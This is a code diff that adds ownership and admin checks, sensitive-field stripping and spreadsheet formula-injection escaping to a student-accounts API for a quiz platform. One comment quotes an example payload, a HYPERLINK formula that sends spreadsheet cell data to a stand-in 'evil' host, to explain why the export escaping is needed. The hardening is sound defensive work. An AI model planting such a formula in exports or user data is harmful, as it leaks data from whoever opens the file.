@@ -10,7 +10,13 @@ import csv
 import re
 from app.models.user import UserCreate, StudentProfileUpdate, StudentQuizScheduleCreate
 from app.models.organization import OrgStudentCreate, AdminSoloStudentCreate
-from app.core.security import get_current_admin, hash_password, viewer_is_admin
+from app.core.security import (
+    get_current_admin,
+    get_current_user,
+    get_token_from_header_or_query,
+    hash_password,
+    viewer_is_admin,
+)
 from app.core.schooling import (
     normalize_country,
     normalize_school_level,
@@ -30,6 +36,34 @@ router = APIRouter(
     prefix="/students",
     tags=["Students"]
 )
+
+# Fields nobody but the database layer ever needs — never returned to a
+# client, admin included, since an admin token doesn't need the password hash
+# either.
+_SENSITIVE_FIELDS = ("password", "otp", "otp_expiry", "reset_otp", "reset_otp_expiry")
+
+
+def _strip_sensitive(student: dict) -> dict:
+    for field in _SENSITIVE_FIELDS:
+        student.pop(field, None)
+    return student
+
+
+async def require_self_or_admin(student_id: str, token: dict) -> dict:
+    """Allow the account owner (a student token matching this id) or any
+    admin token. Returns the student doc; raises 403/404 otherwise."""
+    student = await db.users.find_one({"student_id": student_id, "role": "student"})
+    if not student:
+        raise HTTPException(status_code=404, detail="Student not found")
+    if token.get("role") == "admin":
+        return student
+    if (
+        token.get("role") == "student"
+        and ObjectId.is_valid(token.get("user_id", ""))
+        and str(student["_id"]) == token["user_id"]
+    ):
+        return student
+    raise HTTPException(status_code=403, detail="You can only access your own account")
 
 
 @router.get("/schooling-options")
@@ -121,6 +155,22 @@ async def _build_quiz_result_rows(quiz_id: str):
     return results
 
 
+# Cell values that start with one of these are live formulas to Excel/Sheets
+# when the file is opened — e.g. a student naming themselves
+# =HYPERLINK("http://evil/steal?"&A1) turns a routine results export into
+# code that runs in whichever admin opens it. Neutralise by prefixing a
+# leading apostrophe, which every spreadsheet app renders as literal text
+# instead of evaluating. Only touches values in exported files, not the name
+# as stored or shown anywhere else in the app.
+_FORMULA_PREFIXES = ("=", "+", "-", "@", "\t", "\r")
+
+
+def _spreadsheet_safe(value):
+    if isinstance(value, str) and value.startswith(_FORMULA_PREFIXES):
+        return "'" + value
+    return value
+
+
 def _create_csv(rows):
     output = StringIO()
     writer = csv.writer(output)
@@ -138,9 +188,9 @@ def _create_csv(rows):
 
     for row in rows:
         writer.writerow([
-            row.get("student_id"),
-            row.get("student_name"),
-            row.get("quiz_title"),
+            _spreadsheet_safe(row.get("student_id")),
+            _spreadsheet_safe(row.get("student_name")),
+            _spreadsheet_safe(row.get("quiz_title")),
             row.get("score"),
             row.get("percentage"),
             row.get("time_taken"),
@@ -173,10 +223,10 @@ def _create_excel(rows):
 
     for row in rows:
         sheet.append([
-            row.get("student_id"),
-            row.get("student_name"),
+            _spreadsheet_safe(row.get("student_id")),
+            _spreadsheet_safe(row.get("student_name")),
             # row.get("quiz_id"),
-            row.get("quiz_title"),
+            _spreadsheet_safe(row.get("quiz_title")),
             row.get("score"),
             row.get("percentage"),
             row.get("time_taken"),
@@ -361,6 +411,7 @@ def _create_certificate_pdf(student, quiz, submission):
 
 @router.get("/")
 async def get_students(
+    admin: dict = Depends(get_current_admin),
     skip: int = Query(0, ge=0),
     limit: int = Query(50, ge=1, le=200),
     search: Optional[str] = Query(None, description="matches name, email or student_id"),
@@ -454,18 +505,13 @@ async def get_students(
 
 
 @router.get("/{student_id}")
-async def get_student(student_id: str):
-
-    student = await db.users.find_one(
-        {"student_id": student_id}
-    )
-
-    if not student:
-        return {"message": "Student not found"}
+async def get_student(student_id: str, token: dict = Depends(get_current_user)):
+    student = await require_self_or_admin(student_id, token)
 
     from app.services.student_accounts import official_name
     student["_id"] = str(student["_id"])
     student["name"] = official_name(student)
+    _strip_sensitive(student)
 
     submissions = []
     total_score = 0
@@ -513,7 +559,7 @@ async def delete_student(student_id: str, admin: dict = Depends(get_current_admi
 
 
 @router.get("/organization/{org_id}")
-async def get_org_students(org_id: str):
+async def get_org_students(org_id: str, admin: dict = Depends(get_current_admin)):
 
     students = []
 
@@ -531,7 +577,8 @@ async def get_org_students(org_id: str):
 
 @router.get("/year-group/{year_group}")
 async def get_students_by_year_group(
-    year_group: str
+    year_group: str,
+    admin: dict = Depends(get_current_admin),
 ):
 
     students = []
@@ -632,11 +679,8 @@ async def set_student_payment(
 
 
 @router.get("/dashboard/{student_id}")
-async def student_dashboard(student_id: str):
-
-    student = await db.users.find_one(
-        {"student_id": student_id}
-    )
+async def student_dashboard(student_id: str, token: dict = Depends(get_current_user)):
+    student = await require_self_or_admin(student_id, token)
 
     quizzes = await db.quizzes.count_documents({})
 
@@ -654,7 +698,9 @@ async def student_dashboard(student_id: str):
 
 
 @router.get("/results/{student_id}")
-async def student_results(student_id: str, is_admin: bool = Depends(viewer_is_admin)):
+async def student_results(student_id: str, token: dict = Depends(get_current_user)):
+    await require_self_or_admin(student_id, token)
+    is_admin = token.get("role") == "admin"
 
     results = []
     quiz_cache: dict = {}
@@ -682,14 +728,10 @@ async def student_results(student_id: str, is_admin: bool = Depends(viewer_is_ad
 async def export_student_results(
     student_id: str,
     format: str = "csv",
-    is_admin: bool = Depends(viewer_is_admin),
+    token: dict = Depends(get_current_user),
 ):
-    student = await db.users.find_one({"student_id": student_id})
-    if not student:
-        raise HTTPException(
-            status_code=404,
-            detail="Student not found"
-        )
+    student = await require_self_or_admin(student_id, token)
+    is_admin = token.get("role") == "admin"
 
     rows = await _build_student_result_rows(student_id, is_admin=is_admin)
     if not rows:
@@ -746,14 +788,12 @@ async def export_student_results(
 async def generate_certificate(
     student_id: str,
     quiz_id: str,
-    is_admin: bool = Depends(viewer_is_admin),
+    # Reached via a plain <a href>/<iframe src> in the portal, which can't
+    # attach an Authorization header — accepts the token via ?token= too.
+    token: dict = Depends(get_token_from_header_or_query),
 ):
-    student = await db.users.find_one({"student_id": student_id})
-    if not student:
-        raise HTTPException(
-            status_code=404,
-            detail="Student not found"
-        )
+    student = await require_self_or_admin(student_id, token)
+    is_admin = token.get("role") == "admin"
 
     if not ObjectId.is_valid(quiz_id):
         raise HTTPException(
@@ -803,16 +843,8 @@ async def generate_certificate(
 async def export_quiz_results(
     quiz_id: str,
     format: str = "csv",
-    is_admin: bool = Depends(viewer_is_admin),
+    admin: dict = Depends(get_current_admin),
 ):
-    if not is_admin:
-        quiz = await db.quizzes.find_one({"_id": ObjectId(quiz_id)}) if ObjectId.is_valid(quiz_id) else None
-        if not results_visible(quiz):
-            raise HTTPException(
-                status_code=403,
-                detail="Results for this quiz have not been released yet."
-            )
-
     rows = await _build_quiz_result_rows(quiz_id)
     if not rows:
         raise HTTPException(
@@ -865,7 +897,8 @@ async def export_quiz_results(
 
 
 @router.get("/notifications/{student_id}")
-async def notifications(student_id: str):
+async def notifications(student_id: str, token: dict = Depends(get_current_user)):
+    await require_self_or_admin(student_id, token)
 
     notifications = []
 
@@ -881,14 +914,10 @@ async def notifications(student_id: str):
 @router.put("/{student_id}/year-group")
 async def update_year_group(
     student_id: str,
-    year_group: str
+    year_group: str,
+    token: dict = Depends(get_current_user),
 ):
-    student = await db.users.find_one({"student_id": student_id})
-    if not student:
-        raise HTTPException(
-            status_code=404,
-            detail="Student not found"
-        )
+    student = await require_self_or_admin(student_id, token)
 
     try:
         year_group = normalize_school_level(student.get("country"), year_group)
@@ -913,17 +942,8 @@ async def update_year_group(
 
 
 @router.get("/{student_id}/dashboard")
-async def dashboard(student_id: str):
-
-    student = await db.users.find_one(
-        {"student_id": student_id}
-    )
-
-    if not student:
-        raise HTTPException(
-            status_code=404,
-            detail="Student not found"
-        )
+async def dashboard(student_id: str, token: dict = Depends(get_current_user)):
+    student = await require_self_or_admin(student_id, token)
 
     year_group = student.get("year_group")
     org_id = student.get("organization_id")
@@ -1033,12 +1053,8 @@ async def dashboard(student_id: str):
 
 
 @router.get("/available-quizzes/{student_id}")
-async def available_quizzes(student_id: str):
-    student = await db.users.find_one(
-        {"student_id": student_id}
-    )
-    if not student:
-        return {"message": "Student not found"}
+async def available_quizzes(student_id: str, token: dict = Depends(get_current_user)):
+    student = await require_self_or_admin(student_id, token)
 
     year_group = student.get("year_group")
     org_id = student.get("organization_id")
@@ -1217,13 +1233,15 @@ def _schedule_close(quiz: dict, start: datetime) -> datetime:
 
 
 @router.put("/{student_id}/profile")
-async def update_student_profile(student_id: str, payload: StudentProfileUpdate):
+async def update_student_profile(
+    student_id: str,
+    payload: StudentProfileUpdate,
+    token: dict = Depends(get_current_user),
+):
     """A student edits their own contact details / year group from the portal."""
     from app.services.student_accounts import student_public
 
-    student = await db.users.find_one({"student_id": student_id, "role": "student"})
-    if not student:
-        raise HTTPException(status_code=404, detail="Student not found")
+    student = await require_self_or_admin(student_id, token)
 
     updates: dict = {}
     if payload.name is not None:
@@ -1273,11 +1291,9 @@ async def update_student_profile(student_id: str, payload: StudentProfileUpdate)
 
 
 @router.get("/{student_id}/schedules")
-async def list_student_schedules(student_id: str):
+async def list_student_schedules(student_id: str, token: dict = Depends(get_current_user)):
     """Solo students only — quizzes assigned to them and any start time they've booked."""
-    student = await db.users.find_one({"student_id": student_id, "role": "student"})
-    if not student:
-        raise HTTPException(status_code=404, detail="Student not found")
+    student = await require_self_or_admin(student_id, token)
     if student.get("organization_id"):
         return []
 
@@ -1318,10 +1334,12 @@ async def list_student_schedules(student_id: str):
 
 
 @router.post("/{student_id}/schedules")
-async def set_student_schedule(student_id: str, payload: StudentQuizScheduleCreate):
-    student = await db.users.find_one({"student_id": student_id, "role": "student"})
-    if not student:
-        raise HTTPException(status_code=404, detail="Student not found")
+async def set_student_schedule(
+    student_id: str,
+    payload: StudentQuizScheduleCreate,
+    token: dict = Depends(get_current_user),
+):
+    student = await require_self_or_admin(student_id, token)
     if student.get("organization_id"):
         raise HTTPException(status_code=403, detail="Your school sets your quiz times.")
 
@@ -1383,7 +1401,12 @@ async def set_student_schedule(student_id: str, payload: StudentQuizScheduleCrea
 
 
 @router.delete("/{student_id}/schedules/{quiz_id}")
-async def clear_student_schedule(student_id: str, quiz_id: str):
+async def clear_student_schedule(
+    student_id: str,
+    quiz_id: str,
+    token: dict = Depends(get_current_user),
+):
+    await require_self_or_admin(student_id, token)
     res = await db.student_quiz_schedules.delete_one(
         {"student_id": student_id, "quiz_id": quiz_id}
     )
@@ -1443,9 +1466,11 @@ async def admin_add_solo_student(
 
 
 @router.post("/add")
-async def add_student(user: UserCreate):
+async def add_student(user: UserCreate, admin: dict = Depends(get_current_admin)):
     """
-    Add a new student to the system
+    Add a new student to the system.
+    Superseded by /manual-add for normal use; kept (admin-only) in case
+    anything internal still calls this lower-level form.
     """
 
     existing = await db.users.find_one(
